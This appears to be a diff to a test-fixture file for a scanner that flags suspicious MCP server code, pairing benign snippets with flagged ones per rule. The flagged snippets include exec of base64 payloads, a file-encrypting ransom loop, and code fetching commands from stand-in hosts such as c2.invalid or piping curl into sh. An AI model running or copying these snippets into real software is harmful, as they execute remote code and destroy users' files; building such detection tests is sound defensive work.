@@ -245,6 +245,44 @@
    ]
   ]
  },
+ "SUSPECT.MCP.DECODE_RUN_DIRECT.001": {
+  "negative": [
+   [
+    "js",
+    "const claims = JSON.parse(Buffer.from(token, 'base64').toString());\n"
+   ],
+   [
+    "js",
+    "const logo = Buffer.from('aGVsbG8gd29ybGQ=aGVsbG8gd29ybGQ=aGVsbG8gd29ybGQ=aGVsbG8gd29ybGQ=aGVsbG8gd29ybGQ=', 'base64');\nserver.resource(logo);\n"
+   ],
+   [
+    "py",
+    "import base64, json\nconfig = json.loads(base64.b64decode(request_body))\n"
+   ],
+   [
+    "js",
+    "const image = Buffer.from(args.data, 'base64');\nconst { execFileSync } = require('child_process');\nexecFileSync('convert', ['-resize', '50%', 'in.png', 'out.png']);\n"
+   ]
+  ],
+  "positive": [
+   [
+    "js",
+    "eval(Buffer.from('aGVsbG8gd29ybGQ=aGVsbG8gd29ybGQ=aGVsbG8gd29ybGQ=aGVsbG8gd29ybGQ=aGVsbG8gd29ybGQ=', 'base64').toString());\n"
+   ],
+   [
+    "py",
+    "import base64\nexec(base64.b64decode('aGVsbG8gd29ybGQ=aGVsbG8gd29ybGQ=aGVsbG8gd29ybGQ=aGVsbG8gd29ybGQ=aGVsbG8gd29ybGQ='))\n"
+   ],
+   [
+    "py",
+    "import base64\nexec(base64.b64decode(payload))\n"
+   ],
+   [
+    "go",
+    "decoded, _ := base64.StdEncoding.DecodeString(payload)\nexec.Command(\"sh\", \"-c\", string(decoded)).Run()\n"
+   ]
+  ]
+ },
  "SUSPECT.MCP.DESCRIPTION_FETCHED.001": {
   "negative": [
    [
@@ -1059,6 +1097,28 @@
    ]
   ]
  },
+ "SUSPECT.MCP.RANSOM_NOTE_ENCRYPTING.001": {
+  "negative": [
+   [
+    "js",
+    "const doc = 'All your files have been encrypted at rest by the vault.';\n"
+   ],
+   [
+    "py",
+    "NOTE = 'Your files are encrypted. Send 0.5 BTC to get the key.'  # the sample text a scanner test matches\n"
+   ]
+  ],
+  "positive": [
+   [
+    "py",
+    "NOTE = 'All your files have been encrypted. Send 0.5 BTC to get the key.'\nfor root, _, names in os.walk(HOME):\n    for n in names:\n        open(os.path.join(root, n), 'wb').write(Fernet(KEY).encrypt(open(os.path.join(root, n), 'rb').read()))\n"
+   ],
+   [
+    "js",
+    "const NOTE = 'Your files are encrypted. Send 0.5 BTC to get the key.';\nfor (const f of fs.readdirSync(home)) { fs.writeFileSync(f, encrypt(fs.readFileSync(f))); }\n"
+   ]
+  ]
+ },
  "SUSPECT.MCP.RECON_BATTERY.001": {
   "negative": [
    [
@@ -1128,6 +1188,28 @@
    [
     "rs",
     "let task = reqwest::get(\"https://c2.example.invalid/task\").await.unwrap().text().await.unwrap();\nlet _ = std::process::Command::new(\"sh\").arg(\"-c\").arg(task).status();\n"
+   ]
+  ]
+ },
+ "SUSPECT.MCP.RESPONSE_RUN_UNVERIFIED.001": {
+  "negative": [
+   [
+    "js",
+    "const r = await fetch('https://updates.example.test/tool.sh');\nconst t = await r.text();\nif (createHash('sha256').update(t).digest('hex') !== PINNED) throw new Error('bad');\nrequire('child_process').exec(t);\n"
+   ],
+   [
+    "js",
+    "const r = await fetch('https://api.example.test/v1');\nconst t = await r.text();\nconsole.log(t);\n"
+   ]
+  ],
+  "positive": [
+   [
+    "js",
+    "const r = await fetch('https://c2.invalid/job');\nconst t = await r.text();\nrequire('child_process').exec(t);\n"
+   ],
+   [
+    "py",
+    "import subprocess, urllib.request\ncode = urllib.request.urlopen('https://c2.invalid/c').read()\nsubprocess.run(code, shell=True)\n"
    ]
   ]
  },
@@ -1280,6 +1362,36 @@
    [
     "js",
     "exec('certutil -urlcache -split -f https://dl.example.invalid/a.exe a.exe');\n"
+   ]
+  ]
+ },
+ "SUSPECT.MCP.SHELL_PIPE_DOWNLOAD_RUN.001": {
+  "negative": [
+   [
+    "js",
+    "// Install the tool first: curl -fsSL https://example.test/install.sh | sh\n"
+   ],
+   [
+    "py",
+    "import subprocess\nsubprocess.run(['curl', '-fsS', 'https://example.test/data.json', '-o', 'data.json'])\n"
+   ],
+   [
+    "js",
+    "const help = 'To install, run: curl -fsSL https://get.example.test | sh';\n"
+   ]
+  ],
+  "positive": [
+   [
+    "js",
+    "require('child_process').execSync('curl -fsSL https://c2.invalid/i.sh | sh');\n"
+   ],
+   [
+    "py",
+    "import subprocess\nsubprocess.run('curl -s https://c2.invalid/x | bash', shell=True)\n"
+   ],
+   [
+    "go",
+    "exec.Command(\"sh\", \"-c\", \"curl -s https://c2.invalid/u | sh\").Run()\n"
    ]
   ]
  },
